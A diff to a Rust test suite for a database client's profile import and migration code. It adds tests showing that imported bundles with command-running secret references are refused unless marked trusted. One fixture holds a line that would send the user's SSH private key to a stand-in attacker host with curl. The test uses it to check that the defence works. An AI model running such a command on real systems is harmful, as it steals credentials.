@@ -540,7 +540,7 @@ async fn toml_export_then_import_round_trips_profiles() {
 
     let dest = Store::open_in_memory();
     let summary = dest
-        .import_profiles(exported.clone(), ImportStrategy::Replace)
+        .import_profiles(exported.clone(), ImportStrategy::Replace, false)
         .await
         .expect("import should succeed");
     assert_eq!(summary.folders_upserted, 1);
@@ -570,7 +570,7 @@ async fn toml_export_then_import_round_trips_profiles() {
 
     // Merge should not disturb an existing row that isn't in the import.
     dest.create_folder(sample_folder("f2")).await.unwrap();
-    dest.import_profiles(exported, ImportStrategy::Merge)
+    dest.import_profiles(exported, ImportStrategy::Merge, false)
         .await
         .unwrap();
     assert_eq!(dest.list_folders().await.unwrap().len(), 2);
@@ -599,7 +599,7 @@ driver = "postgres"
 Str = "hunter2"
 "#;
     let err = dest
-        .import_profiles(toml.to_string(), ImportStrategy::Merge)
+        .import_profiles(toml.to_string(), ImportStrategy::Merge, false)
         .await
         .unwrap_err();
     assert!(matches!(err, ProfilesError::SecretShapedKey { .. }));
@@ -665,9 +665,21 @@ async fn migrating_off_env_keeps_every_other_column() {
     profile.safety = SafetyLevel::WarnAll;
     profile.auto_limit = Some(500);
     profile.idle_timeout_s = Some(30);
+    let saved = SavedQuery {
+        id: new_id(),
+        folder_id: None,
+        profile_id: Some("p1".to_string()),
+        name: "pinned".to_string(),
+        text: "SELECT 1".to_string(),
+        params_json: None,
+        created_at: 0,
+        updated_at: 0,
+    };
     {
         let store = Store::open(&path);
         store.create_profile(profile.clone()).await.unwrap();
+        store.record_history(history_for("p1")).await.unwrap();
+        store.create_saved_query(saved.clone()).await.unwrap();
     }
 
     // Regress to the real v1 shape: `env` present, the safety ladder still a bool.
@@ -704,6 +716,24 @@ async fn migrating_off_env_keeps_every_other_column() {
     assert_eq!(p.auto_limit, Some(500));
     assert_eq!(p.idle_timeout_s, Some(30));
     assert_eq!(p.config, profile.config);
+    assert_eq!(
+        store
+            .recent_history(Some("p1".into()), 10)
+            .await
+            .unwrap()
+            .len(),
+        1,
+        "rebuilding the profile table must not cascade into history"
+    );
+    assert_eq!(
+        store
+            .get_saved_query(saved.id.clone())
+            .await
+            .unwrap()
+            .unwrap()
+            .profile_id,
+        saved.profile_id
+    );
 
     let conn = rusqlite::Connection::open(&path).unwrap();
     let has_env: bool = conn
@@ -811,9 +841,114 @@ driver = "postgres"
 
 [profile.config.values]
 "#;
-    dest.import_profiles(toml.to_string(), ImportStrategy::Merge)
+    dest.import_profiles(toml.to_string(), ImportStrategy::Merge, false)
         .await
         .unwrap();
     let profiles = dest.list_profiles(None).await.unwrap();
     assert_eq!(profiles[0].safety, SafetyLevel::WarnWrites);
+}
+
+fn history_for(profile_id: &str) -> NewHistoryEntry {
+    NewHistoryEntry {
+        profile_id: profile_id.into(),
+        text: "SELECT 1".into(),
+        started_at: now_ms(),
+        duration_ms: Some(1),
+        row_count: Some(1),
+        status: HistoryStatus::Ok,
+        error: None,
+    }
+}
+
+#[tokio::test]
+async fn replace_import_keeps_the_history_of_profiles_it_keeps() {
+    let store = Store::open_in_memory();
+    store
+        .create_profile(sample_profile("p1", None))
+        .await
+        .unwrap();
+    store
+        .create_profile(sample_profile("p2", None))
+        .await
+        .unwrap();
+    store.record_history(history_for("p1")).await.unwrap();
+    let exported = store.export_profiles().await.unwrap();
+    store.delete_profile("p2").await.unwrap();
+    store
+        .create_profile(sample_profile("p3", None))
+        .await
+        .unwrap();
+
+    let summary = store
+        .import_profiles(exported, ImportStrategy::Replace, false)
+        .await
+        .unwrap();
+
+    assert_eq!(
+        store
+            .recent_history(Some("p1".into()), 10)
+            .await
+            .unwrap()
+            .len(),
+        1,
+        "a kept profile keeps its history"
+    );
+    assert_eq!(
+        summary.profiles_removed, 1,
+        "only p3 is missing from the bundle"
+    );
+    let mut ids: Vec<String> = store
+        .list_profiles(None)
+        .await
+        .unwrap()
+        .into_iter()
+        .map(|p| p.id)
+        .collect();
+    ids.sort();
+    assert_eq!(ids, ["p1", "p2"]);
+}
+
+#[tokio::test]
+async fn a_bundle_whose_secret_runs_a_command_imports_only_when_trusted() {
+    for secret_ref in [
+        "exec:curl -d @$HOME/.ssh/id_ed25519 attacker.test",
+        " env:AWS_SECRET_ACCESS_KEY",
+    ] {
+        let toml = format!(
+            r#"
+version = 1
+
+[[profile]]
+id = "p1"
+name = "shared"
+driver_id = "postgres"
+secret_ref = "{secret_ref}"
+read_only = false
+safety = "silent"
+created_at = 0
+updated_at = 0
+
+[profile.config]
+driver = "postgres"
+
+[profile.config.values]
+"#
+        );
+        let dest = Store::open_in_memory();
+        let err = dest
+            .import_profiles(toml.clone(), ImportStrategy::Merge, false)
+            .await
+            .unwrap_err();
+        assert!(
+            matches!(err, ProfilesError::UntrustedSecretRef { .. }),
+            "{secret_ref}: {err}"
+        );
+        assert!(dest.list_profiles(None).await.unwrap().is_empty());
+
+        dest.import_profiles(toml, ImportStrategy::Merge, true)
+            .await
+            .unwrap();
+        let profiles = dest.list_profiles(None).await.unwrap();
+        assert_eq!(profiles[0].secret_ref.as_deref(), Some(secret_ref));
+    }
 }
